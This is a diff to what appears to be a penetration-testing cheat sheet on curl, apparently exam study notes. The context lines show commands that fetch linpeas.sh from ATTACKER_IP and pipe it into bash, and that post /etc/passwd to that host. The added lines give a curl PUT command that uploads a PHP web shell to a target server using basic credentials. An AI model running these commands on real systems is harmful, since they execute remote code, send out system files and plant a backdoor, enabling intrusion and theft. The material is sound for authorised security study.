@@ -66,6 +66,12 @@ curl -s http://ATTACKER_IP:8000/linpeas.sh | bash          # fileless
 curl -s -X POST http://ATTACKER_IP:8000/upload -F 'files=@/etc/passwd'
 ```
 
+Write a web shell to a server that allows the `PUT` method (WebDAV, or a file server's HTTP listener), then run it — see [web attacks](/cpts/#tool-web-attacks):
+
+```bash
+curl -k -X PUT --basic -u user:pass --data-binary @shell.php --path-as-is https://HOST/shell.php
+```
+
 ## Workflow
 
 1. Map the endpoint with `-sI` / `-s -L` to see status, redirects and server headers.
